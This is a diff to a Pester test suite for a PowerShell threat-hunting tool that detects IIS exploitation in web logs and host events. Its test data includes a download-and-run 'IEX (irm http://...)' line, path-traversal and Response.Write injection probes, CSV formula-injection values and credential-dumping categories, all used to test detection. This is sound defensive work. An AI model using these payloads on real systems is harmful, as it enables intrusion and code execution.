@@ -9,6 +9,11 @@ BeforeAll {
     $start = $Source.IndexOf('$IocIPs = @(')
     $end = $Source.IndexOf('# ----------------------------------------------------------------- helpers')
     . ([scriptblock]::Create($Source.Substring($start, $end - $start)))
+
+    # One capture stub for the script's Add-Finding (the real one lives after the helpers header and prints to the console).
+    $script:Captured = New-Object System.Collections.Generic.List[object]
+    function Add-Finding { param([string]$Check, [string]$Severity, [string]$Detail, [string]$EvidenceType, [string]$Confidence, [string]$RuleId, [hashtable]$Extra)
+        $script:Captured.Add([pscustomobject]@{ Check = $Check; Severity = $Severity; Detail = $Detail; EvidenceType = $EvidenceType; Confidence = $Confidence; RuleId = $RuleId; Extra = $Extra }) }
 }
 
 Describe 'Script file' {
@@ -345,12 +350,11 @@ Describe 'IIS log pass (Invoke-IisLogScan)' {
             '2026-12-09 10:01:00 10.0.0.5 GET /index.html - 443 - 192.0.2.10 Mozilla 200 0 0 300 2'
         ) | Set-Content -LiteralPath (Join-Path $LogDir 'u_ex261209.log')
 
-        $script:Results = New-Object System.Collections.Generic.List[object]
-        function Add-Finding { param([string]$Check, [string]$Severity, [string]$Detail, [string]$EvidenceType, [string]$Confidence, [string]$RuleId, [hashtable]$Extra)
-            $script:Results.Add([pscustomobject]@{ Check = $Check; Severity = $Severity; Detail = $Detail; EvidenceType = $EvidenceType; Confidence = $Confidence; RuleId = $RuleId; Extra = $Extra }) }
         $staged = @([pscustomobject]@{ Name = 'dump.zip' })
         $logFiles = @(Get-ChildItem -LiteralPath $LogDir -File)
+        $Captured.Clear()
         Invoke-IisLogScan -Files $logFiles -Since ([datetime]'2026-01-01') -Staged $staged | Out-Null
+        $script:Results = $Captured.ToArray()
     }
     AfterAll { Remove-Item -LiteralPath $LogDir -Recurse -Force -ErrorAction SilentlyContinue }
 
@@ -383,10 +387,9 @@ Describe 'Behavioural rules fire through the log pass' {
             '#Fields: date time c-ip cs-method cs-uri-stem cs-uri-query sc-status sc-bytes'
             '2026-12-09 10:00:01 203.0.113.9 GET /WinSxS/x/default.aspx %23If%20P=0 200 10'
         ) | Set-Content -LiteralPath (Join-Path $LogDir2 'u_ex261209b.log')
-        $script:Results2 = New-Object System.Collections.Generic.List[object]
-        function Add-Finding { param([string]$Check, [string]$Severity, [string]$Detail, [string]$EvidenceType, [string]$Confidence, [string]$RuleId, [hashtable]$Extra)
-            $script:Results2.Add([pscustomobject]@{ Check = $Check; Severity = $Severity; Detail = $Detail; EvidenceType = $EvidenceType; Confidence = $Confidence; RuleId = $RuleId; Extra = $Extra }) }
+        $Captured.Clear()
         Invoke-IisLogScan -Files @(Get-ChildItem -LiteralPath $LogDir2 -File) -Since ([datetime]'2026-01-01') -Staged @() | Out-Null
+        $script:Results2 = $Captured.ToArray()
     }
     AfterAll { Remove-Item -LiteralPath $LogDir2 -Recurse -Force -ErrorAction SilentlyContinue }
 
@@ -698,15 +701,12 @@ Describe 'Behavioural rules (B3 / NEM-HTTP-*)' {
 
 Describe 'Event correlation (Phase C / NEM-CORR-001)' {
     BeforeAll {
-        $script:CorrOut = New-Object System.Collections.Generic.List[object]
-        function Add-Finding { param([string]$Check, [string]$Severity, [string]$Detail, [string]$EvidenceType, [string]$Confidence, [string]$RuleId, [hashtable]$Extra)
-            $script:CorrOut.Add([pscustomobject]@{ Check = $Check; Severity = $Severity; Detail = $Detail; EvidenceType = $EvidenceType; Confidence = $Confidence; RuleId = $RuleId; Extra = $Extra }) }
         function Susp($Ip, $Min, [string[]]$Patterns, [string[]]$Rules, $Sev = 'Medium', $Status = '200', $Line = 1, $Site = '') {
             [pscustomobject]@{ TimestampUtc = [datetime]::new(2026, 12, 9, 10, $Min, 0, [DateTimeKind]::Utc); ClientIp = $Ip; SiteId = $Site; UriStem = '/x'; HttpStatus = $Status; SourceFile = 'C:\logs\u_ex.log'; LineNumber = $Line; Patterns = $Patterns; RuleIds = $Rules; Severity = $Sev }
         }
-        function CorrFindings { @($CorrOut | Where-Object { $_.RuleId -eq 'NEM-CORR-001' }) }
+        function CorrFindings { @($Captured | Where-Object { $_.RuleId -eq 'NEM-CORR-001' }) }
     }
-    BeforeEach { $script:CorrOut.Clear() }
+    BeforeEach { $Captured.Clear() }
 
     It 'correlates several requests from one IP in the window into one sequence' {
         $recs = @(
@@ -876,5 +876,302 @@ Describe 'Output cap (Phase D)' {
         Test-FindingDropped 10  'Info'   10 | Should -BeTrue
         Test-FindingDropped 10  'Medium' 10 | Should -BeTrue
         Test-FindingDropped 999 'High'   10 | Should -BeFalse
+    }
+}
+
+
+Describe 'Log reading (2.0.0 audit fixes)' {
+    BeforeAll {
+        function New-AuditLog([string[]]$Lines, [string]$Name) {
+            if (-not $Name) { $Name = [guid]::NewGuid().ToString('N') + '.log' }
+            $p = Join-Path $TestDrive $Name
+            [System.IO.File]::WriteAllLines($p, [string[]]$Lines)
+            $p
+        }
+        $script:Hdr = '#Fields: date time c-ip cs-method cs-uri-stem cs-uri-query cs(User-Agent) sc-status sc-bytes'
+    }
+    BeforeEach { $LogReadIssues.Clear() }
+
+    It 'reads a log that another process holds open for writing (the live IIS log)' {
+        $p = New-AuditLog @($Hdr, '2026-12-09 10:00:01 203.0.113.9 GET /a.aspx - curl 200 10')
+        $w = [IO.FileStream]::new($p, [IO.FileMode]::Open, [IO.FileAccess]::Write, [IO.FileShare]::ReadWrite)
+        try { @(ConvertFrom-W3CLogFile $p).Count | Should -Be 1 } finally { $w.Dispose() }
+        $LogReadIssues.Count | Should -Be 0
+    }
+    It 'records a log that cannot be opened instead of hiding it' {
+        $p = New-AuditLog @($Hdr, '2026-12-09 10:00:01 203.0.113.9 GET /a.aspx - curl 200 10')
+        $w = [IO.FileStream]::new($p, [IO.FileMode]::Open, [IO.FileAccess]::ReadWrite, [IO.FileShare]::None)
+        try { @(ConvertFrom-W3CLogFile $p).Count | Should -Be 0 } finally { $w.Dispose() }
+        $LogReadIssues.Count | Should -Be 1
+        $LogReadIssues[0] | Should -Match ([regex]::Escape((Split-Path $p -Leaf)))
+    }
+    It 'records when the per-file record limit cuts a log short' {
+        $p = New-AuditLog @($Hdr, '2026-12-09 10:00:01 1.1.1.1 GET /a - curl 200 1', '2026-12-09 10:00:02 1.1.1.1 GET /b - curl 200 1', '2026-12-09 10:00:03 1.1.1.1 GET /c - curl 200 1')
+        @(ConvertFrom-W3CLogFile $p ([datetime]::MinValue) 2).Count | Should -Be 2
+        ($LogReadIssues -join ';') | Should -Match 'limit'
+    }
+    It 'does not call a log cut short when it holds exactly the limit' {
+        $p = New-AuditLog @($Hdr, '2026-12-09 10:00:01 1.1.1.1 GET /a - curl 200 1', '2026-12-09 10:00:02 1.1.1.1 GET /b - curl 200 1', '')
+        @(ConvertFrom-W3CLogFile $p ([datetime]::MinValue) 2).Count | Should -Be 2
+        $LogReadIssues.Count | Should -Be 0
+    }
+    It 'applies -Since in local time to the UTC log timestamps' {
+        $since = [datetime]'2026-12-08'    # local midnight, exactly as the -Since parameter delivers it
+        $inside  = $since.ToUniversalTime().AddMinutes(30).ToString('yyyy-MM-dd HH:mm:ss')
+        $outside = $since.ToUniversalTime().AddMinutes(-30).ToString('yyyy-MM-dd HH:mm:ss')
+        $p = New-AuditLog @($Hdr, "$outside 1.1.1.1 GET /before - curl 200 1", "$inside 1.1.1.1 GET /after - curl 200 1")
+        $r = @(ConvertFrom-W3CLogFile $p $since)
+        $r.Count      | Should -Be 1
+        $r[0].UriStem | Should -Be '/after'
+    }
+    It 'pre-check skips an ordinary request but keeps <Case>' -ForEach @(
+        @{ Case = 'a percent-encoded query'; Line = '2026-12-09 10:00:02 192.0.2.10 GET /x.aspx a=%41 Mozilla 200 10' }
+        @{ Case = 'a cookieless segment';    Line = '2026-12-09 10:00:02 192.0.2.10 GET /app/(S(abc))/x.aspx - Mozilla 200 10' }
+        @{ Case = 'a scanner User-Agent';    Line = '2026-12-09 10:00:02 192.0.2.10 GET / - nemesis-killworld-go 200 10' }
+        @{ Case = 'an indicator IP';         Line = '2026-12-09 10:00:02 38.107.226.234 GET / - Mozilla 200 10' }
+        @{ Case = 'a staged file name';      Line = '2026-12-09 10:00:02 192.0.2.10 GET /dump.zip - Mozilla 200 10' }
+    ) {
+        $p = New-AuditLog @($Hdr, '2026-12-09 10:00:01 192.0.2.10 GET /store/item.aspx id=42&page=2 Mozilla/5.0+(Windows+NT+10.0) 200 10', $Line)
+        $r = @(ConvertFrom-W3CLogFile $p ([datetime]::MinValue) 1000000 (Get-LogPrefilter 'dump.zip'))
+        $r.Count         | Should -Be 1
+        $r[0].LineNumber | Should -Be 3
+    }
+    It 'matches a staged file by the last path segment only (<Url> -> <Hit>)' -ForEach @(
+        @{ Url = '/dump.zip';              Hit = $true }
+        @{ Url = '/files/DUMP.ZIP?x=1';    Hit = $true }
+        @{ Url = '/my+export.csv';         Hit = $true }    # IIS logs the space in "my export.csv" as "+"
+        @{ Url = '/backup-dump.zip';       Hit = $false }
+        @{ Url = '/dump.zip/other.aspx';   Hit = $false }
+        @{ Url = '/';                      Hit = $false }
+    ) {
+        Test-StagedRequest (Get-LogPrefilter 'dump.zip', 'my export.csv').Names $Url | Should -Be $Hit
+    }
+    It 'pre-check keeps every request a behavioural rule fires on: <Stem> <Query> <Ua>' -ForEach @(
+        @{ Stem = '/WinSxS/x/default.aspx';           Query = '%23If%20P=0';                                    Ua = '-' }
+        @{ Stem = '/WinSxS/x/default.aspx';           Query = '%2523If%20P=0';                                  Ua = '-' }
+        @{ Stem = '/app/(S(abcdef))/x';               Query = 'p=..%2f..%2f..%2fweb.config';                    Ua = '-' }
+        @{ Stem = '/winsxs/amd64/default.aspx';       Query = 'a=..%2f..%2f..%2f..%2f&c=Public+Class+X';        Ua = '-' }
+        @{ Stem = '/x.aspx';                          Query = 'p=Response.Write(1);Response.End()';             Ua = '-' }
+        @{ Stem = '/x.aspx';                          Query = 'p=Response.AddHeader(%22X-NemesIIS%22,%22v%22)'; Ua = '-' }
+        @{ Stem = '/x.aspx';                          Query = 'p=Response.Write(12345678-1)';                   Ua = '-' }
+        @{ Stem = '/';                                Query = '-';                                              Ua = 'nemesiis-cve-2026-142748-weaponized' }
+        @{ Stem = '/WINSXS/AMD64_x/////default.aspx'; Query = '-';                                              Ua = '-' }
+    ) {
+        $p = New-AuditLog @($Hdr, "2026-12-09 10:00:01 192.0.2.10 GET $Stem $Query $Ua 200 10")
+        $r = @(ConvertFrom-W3CLogFile $p ([datetime]::MinValue) 1000000 (Get-LogPrefilter))
+        $r.Count | Should -Be 1
+        @(Invoke-NemRules $r[0]).Count | Should -BeGreaterThan 0
+    }
+    It 'pre-check works on the single cs-uri field of an HTTPERR log' {
+        $p = New-AuditLog @(
+            '#Fields: date time c-ip c-port s-ip s-port cs-version cs-method cs-uri sc-status s-siteid s-reason s-queuename'
+            '2026-12-09 10:00:01 192.0.2.10 50000 10.0.0.5 80 HTTP/1.1 GET /index.html 400 1 BadRequest DefaultAppPool'
+            '2026-12-09 10:00:02 192.0.2.10 50001 10.0.0.5 80 HTTP/1.1 GET /a/(S(x))/..%2f..%2fweb.config 400 1 BadRequest DefaultAppPool'
+        ) 'httperr1.log'
+        $r = @(ConvertFrom-HttpErrLogFile $p ([datetime]::MinValue) 1000000 (Get-LogPrefilter))
+        $r.Count         | Should -Be 1
+        $r[0].LineNumber | Should -Be 3
+    }
+}
+
+
+Describe 'Log pass (2.0.0 audit fixes)' {
+    BeforeAll {
+        $script:Hdr2 = '#Fields: date time c-ip cs-method cs-uri-stem cs-uri-query cs(User-Agent) sc-status sc-bytes'
+        function Invoke-TestScan([hashtable]$FileLines, [string[]]$Order, [int]$MaxRule = 200) {
+            $dir = Join-Path $TestDrive ('scan-' + [guid]::NewGuid().ToString('N'))
+            New-Item -ItemType Directory -Path $dir | Out-Null
+            foreach ($n in $FileLines.Keys) { [System.IO.File]::WriteAllLines((Join-Path $dir $n), [string[]]$FileLines[$n]) }
+            $files = @($Order | ForEach-Object { Get-Item -LiteralPath (Join-Path $dir $_) })
+            $Captured.Clear()
+            Invoke-IisLogScan -Files $files -Since ([datetime]'2026-01-01') -Staged @() -MaxRuleFindings $MaxRule | Out-Null
+            $Captured.ToArray()
+        }
+    }
+
+    It 'keeps running the rules after one rule reaches its listing limit' {
+        $lines = @($Hdr2) + @(1..3 | ForEach-Object { "2026-12-09 10:00:0$_ 198.51.100.1 GET / - nemesis-killworld-go 404 10" }) + @('2026-12-09 10:05:00 203.0.113.9 GET /x.aspx p=Response.Write(12345678-1) curl 200 10')
+        $f = Invoke-TestScan @{ 'u_ex1.log' = $lines } @('u_ex1.log') 2
+        @($f | Where-Object { $_.RuleId -eq 'NEM-HTTP-003' -and $_.Severity -eq 'High' }).Count | Should -Be 1
+        $scan = @($f | Where-Object { $_.RuleId -eq 'NEM-HTTP-007' })
+        $scan.Count | Should -Be 3                        # two listed, plus one "more not listed" line
+        ($scan.Detail -join ' ') | Should -Match '1 more'
+    }
+    It 'reports the earliest and latest request per address whatever the file order' {
+        $f = Invoke-TestScan @{
+            'u_ex261210.log' = @($Hdr2, '2026-12-10 09:00:00 38.107.226.234 GET /a - curl 200 10')
+            'u_ex261209.log' = @($Hdr2, '2026-12-09 08:00:00 38.107.226.234 GET /b - curl 200 10')
+        } @('u_ex261210.log', 'u_ex261209.log')
+        $s = @($f | Where-Object Check -eq 'Attacker-IP / exploit requests in IIS logs')
+        $s.Count     | Should -Be 1
+        $s[0].Detail | Should -Match '2026-12-09 08:00:00 -> 2026-12-10 09:00:00'
+    }
+    It 'does not report curly quotes in an ordinary search query' {
+        $f = Invoke-TestScan @{ 'u_ex2.log' = @($Hdr2, '2026-12-09 10:00:01 192.0.2.10 GET /search q=%E2%80%9Cred+shoes%E2%80%9D Mozilla 200 10') } @('u_ex2.log')
+        @($f | Where-Object { $_.Severity -ne 'Info' }).Count | Should -Be 0
+    }
+    It 'still reports Unicode quotes in the URL path as High' {
+        $f = Invoke-TestScan @{ 'u_ex3.log' = @($Hdr2, '2026-12-09 10:00:01 192.0.2.10 GET /%E2%80%9C/WinSxS/x - Mozilla 500 10') } @('u_ex3.log')
+        @($f | Where-Object { $_.Check -eq 'IIS log: Unicode quotes / line separators' -and $_.Severity -eq 'High' }).Count | Should -BeGreaterThan 0
+    }
+    It 'does not match quotes in the query part of an HTTPERR URI' {
+        '2026-12-09 10:00:00 192.0.2.10 50000 10.0.0.5 80 HTTP/1.1 GET /search?q=%E2%80%9Cx%E2%80%9D 400 1 BadRequest Pool' | Should -Not -Match $QuoteRx
+    }
+}
+
+
+Describe 'Report and coverage (2.0.0 audit fixes)' {
+    It 'guards every text column of the CSV, not only Detail' {
+        $row = [pscustomobject]@{ Severity = 'Info'; Check = 'x'; Detail = 'd'; Host = 'h'; Tool = 't'; EvidenceType = 'Context'; Confidence = 'Low'; RuleId = ''
+            TimestampUTC = ''; SourceFile = '+evil.log'; SourceLineNumber = '3'; SourceIP = '@1.2.3.4'; HttpMethod = '=1+1'; HttpStatus = '-1'
+            MatchedIndicators = ''; CorrelationId = ''; RecommendedAction = 'r' }
+        $csv = Get-ReportRows @($row) $true
+        $csv.HttpMethod | Should -Be "'=1+1"
+        $csv.SourceIP   | Should -Be "'@1.2.3.4"
+        $csv.SourceFile | Should -Be "'+evil.log"
+        $csv.HttpStatus | Should -Be "'-1"
+        $csv.Check      | Should -Be 'x'
+        (Get-ReportRows @($row) $false).HttpMethod | Should -Be '=1+1'
+    }
+    It 'counts <State> (optional source: <Optional>) as a gap: <Gap>' -ForEach @(
+        @{ State = 'Access denied';          Optional = $false; Gap = $true }
+        @{ State = 'Read failed';            Optional = $true;  Gap = $true }
+        @{ State = 'Not configured';         Optional = $false; Gap = $true }
+        @{ State = 'Not available';          Optional = $false; Gap = $true }
+        @{ State = 'Not available';          Optional = $true;  Gap = $false }   # no Sysmon, or another antivirus: shown, but not exit code 3
+        @{ State = 'Not configured';         Optional = $true;  Gap = $false }
+        @{ State = 'No relevant events';     Optional = $false; Gap = $false }
+        @{ State = 'Successfully inspected'; Optional = $false; Gap = $false }
+    ) {
+        Test-CoverageGap $State $Optional | Should -Be $Gap
+    }
+    It 'treats a network-path note as information, not as a failed read' {
+        Test-LogNoteIsGap 'network/remote log path (reads may be slow; the share may change during analysis): \\srv\logs' | Should -BeFalse
+        Test-LogNoteIsGap 'access denied: C:\logs\x'               | Should -BeTrue
+        Test-LogNoteIsGap 'file cap (50000) reached under C:\logs' | Should -BeTrue
+        Test-LogNoteIsGap 'log path not found: C:\nope'            | Should -BeTrue
+    }
+}
+
+
+Describe 'Host checks (2.0.0 audit fixes)' {
+    BeforeAll { $script:SelfSquashed = Get-SquashedText $Source }
+
+    It 'recognises every rule test block as the tool''s own code' {
+        foreach ($r in $NemRules) { Test-SelfScriptBlock ('{' + $r.Test.ToString() + '}') $SelfSquashed | Should -BeTrue }
+    }
+    It 'does not skip a foreign script that carries the old marker words' {
+        Test-SelfScriptBlock 'IEX (irm http://198.51.100.7/a.ps1)  # NEMESIIS-HUNT-SELF Add-Finding' $SelfSquashed | Should -BeFalse
+    }
+    It 'does not treat a short fragment of the script as its own code' {
+        Test-SelfScriptBlock 'whoami' $SelfSquashed | Should -BeFalse
+    }
+    It 'keeps indicator words out of the rule blocks, so their own 4104 log entries never match' {
+        foreach ($r in $NemRules) { Test-CmdIoc $r.Test.ToString() | Should -BeFalse }
+    }
+    It 'does not flag the command that starts the tool, but still flags indicator text next to its name' {
+        Test-CmdIoc '.\Valystrum-NemesIIS-Hunt.ps1 -ExitCode -Since 2026-12-01' | Should -BeFalse
+        Test-CmdIoc '& C:\IR\Valystrum-NemesIIS-Hunt.ps1; cmd /c echo RCE:1'    | Should -BeTrue
+    }
+    It 'rates the w3wp child <Image> (<Cl>) as <Sev>' -ForEach @(
+        @{ Image = 'C:\Windows\System32\cmd.exe';                             Cl = 'cmd /c dir';                   Sev = 'High' }
+        @{ Image = 'C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe'; Cl = 'csc.exe /noconfig @x.cmdline'; Sev = 'Info' }
+        @{ Image = 'C:\inetpub\app\bin\roslyn\csc.exe';                       Cl = 'csc.exe /shared';              Sev = 'Info' }
+        @{ Image = 'C:\Windows\Microsoft.NET\Framework64\v4.0.30319\vbc.exe'; Cl = 'vbc.exe /noconfig';            Sev = 'Medium' }
+        @{ Image = 'C:\Program Files\App\helper.exe';                         Cl = 'helper.exe';                   Sev = 'Medium' }
+        @{ Image = 'C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe'; Cl = 'csc.exe zz_probe';             Sev = 'High' }
+    ) {
+        Get-WebChildSeverity $Image $Cl | Should -Be $Sev
+    }
+    It 'rates harvest category "<Cat>" (started by the web server: <Web>) as <Sev>' -ForEach @(
+        @{ Cat = 'Archiving / staging';  Web = $false; Sev = 'Medium' }
+        @{ Cat = 'Archiving / staging';  Web = $true;  Sev = 'High' }
+        @{ Cat = 'Domain discovery';     Web = $false; Sev = 'Medium' }
+        @{ Cat = 'ASP.NET machine keys'; Web = $false; Sev = 'High' }
+        @{ Cat = 'Credential dumping';   Web = $false; Sev = 'High' }
+    ) {
+        Get-HarvestSeverity $Cat $Web | Should -Be $Sev
+    }
+    It 'keeps the always-High harvest categories in the pattern table' {
+        $HarvestAlwaysHigh.Count | Should -BeGreaterThan 0
+        foreach ($c in $HarvestAlwaysHigh) { $Harvest.Keys | Should -Contain $c }
+    }
+    It 'rates the IoC file name <Name> (new in the window: <Recent>, validly signed: <Signed>) as <Sev>' -ForEach @(
+        @{ Name = 'install.ps1'; Recent = $true;  Signed = $false; Sev = 'High' }
+        @{ Name = 'install.ps1'; Recent = $false; Signed = $false; Sev = 'Medium' }
+        @{ Name = 'install.ps1'; Recent = $true;  Signed = $true;  Sev = 'Medium' }
+        @{ Name = 'winsvc.exe';  Recent = $false; Signed = $false; Sev = 'High' }
+        @{ Name = 'winsvc.exe';  Recent = $true;  Signed = $true;  Sev = 'High' }
+    ) {
+        Get-IocFileSeverity $Name $Recent $Signed | Should -Be $Sev
+    }
+    It 'finds no signer for an unsigned file or for a name that is not generic' -Skip:($env:OS -ne 'Windows_NT') {
+        $unsigned = Join-Path $TestDrive 'install.ps1'; Set-Content -LiteralPath $unsigned -Value 'Write-Output 1'
+        Get-GenericNameSigner (Get-Item -LiteralPath $unsigned) | Should -BeNullOrEmpty
+        # A signed Windows binary under another name: the signature is not even looked at.
+        Get-GenericNameSigner (Get-Item -LiteralPath (Join-Path $env:SystemRoot 'System32\cmd.exe')) | Should -BeNullOrEmpty
+    }
+    It 'reads each event log once' {
+        ([regex]::Matches($Source, "Get-Evt -LogName 'Security' -Id 4688")).Count                               | Should -Be 1
+        ([regex]::Matches($Source, "Get-Evt -LogName 'Microsoft-Windows-Sysmon/Operational'")).Count            | Should -Be 1
+        ([regex]::Matches($Source, "Get-Evt -LogName 'Microsoft-Windows-PowerShell/Operational' -Id 4104")).Count | Should -Be 1
+    }
+    It 'walks each web root once' {
+        ([regex]::Matches($Source, 'Get-ChildItem -LiteralPath \$r -Recurse')).Count | Should -Be 1
+    }
+}
+
+
+Describe 'End-to-end run in offline mode' -Skip:($env:OS -ne 'Windows_NT') {
+    BeforeAll {
+        $script:PsExe = (Get-Process -Id $PID).Path
+        $script:E2eHdr = '#Fields: date time c-ip cs-method cs-uri-stem cs-uri-query cs(User-Agent) sc-status sc-bytes'
+        # Runs the real script in a child process over a folder holding one log file; -Lock keeps that file unreadable meanwhile.
+        function Invoke-Hunt([string[]]$Lines, [switch]$Lock) {
+            $id = [guid]::NewGuid().ToString('N')
+            $logs = Join-Path $TestDrive "e2e-logs-$id"; $out = Join-Path $TestDrive "e2e-out-$id"
+            New-Item -ItemType Directory -Path $logs | Out-Null
+            $log = Join-Path $logs 'u_ex261209.log'
+            [System.IO.File]::WriteAllLines($log, [string[]]$Lines)
+            $hold = $null
+            if ($Lock) { $hold = [IO.FileStream]::new($log, [IO.FileMode]::Open, [IO.FileAccess]::ReadWrite, [IO.FileShare]::None) }
+            try {
+                & $PsExe -NoProfile -ExecutionPolicy Bypass -File $ScriptPath -LogPath $logs -OnlyIisLogs -ExitCode -OutDir $out -Since '2026-12-01' | Out-Null
+                $code = $LASTEXITCODE
+            } finally { if ($hold) { $hold.Dispose() } }
+            $csv = @(Get-ChildItem -LiteralPath $out -Filter *.csv)
+            [pscustomobject]@{ Code = $code; Rows = @(Import-Csv -LiteralPath $csv[0].FullName) }
+        }
+    }
+
+    It 'reports a calculated-output probe as High and exits 2' {
+        $r = Invoke-Hunt @($E2eHdr, '2026-12-09 10:05:00 203.0.113.9 GET /x.aspx p=Response.Write(12345678-1) curl 200 10')
+        $r.Code | Should -Be 2
+        $hit = @($r.Rows | Where-Object { $_.RuleId -eq 'NEM-HTTP-003' })
+        $hit.Count       | Should -Be 1
+        $hit[0].Severity | Should -Be 'High'
+        $hit[0].SourceIP | Should -Be '203.0.113.9'
+    }
+    It 'exits 3 on clean logs, because the host itself was not inspected' {
+        $r = Invoke-Hunt @($E2eHdr, '2026-12-09 10:00:01 192.0.2.10 GET /index.html - Mozilla 200 300')
+        $r.Code | Should -Be 3
+        @($r.Rows | Where-Object { $_.Severity -ne 'Info' }).Count | Should -Be 0
+    }
+    It 'records a log file it could not open as a coverage gap' {
+        $r = Invoke-Hunt @($E2eHdr, '2026-12-09 10:00:01 192.0.2.10 GET /index.html - Mozilla 200 300') -Lock
+        $gap = @($r.Rows | Where-Object { $_.Check -like 'Coverage:*' -and $_.Detail -match 'Read failed' -and $_.Detail -match 'u_ex261209\.log' })
+        $gap.Count | Should -Be 1
+        $gap[0].EvidenceType | Should -Be 'CoverageGap'
+    }
+}
+
+
+Describe 'Version' {
+    It 'uses one version number in the script and the changelog' {
+        $Source -match '(?m)^\$ScriptVersion = ''(\d+\.\d+\.\d+)''' | Should -BeTrue
+        $v = [regex]::Escape($Matches[1])
+        $Source | Should -Match "Version:\s+$v"
+        $Source | Should -Not -Match 'Hunt v\d+\.\d+\.\d+'   # the banner prints the variable, not a second literal
+        (Get-Content -LiteralPath (Join-Path $PSScriptRoot '..\CHANGELOG.md') -Raw) | Should -Match "(?m)^## \[$v\]"
     }
 }
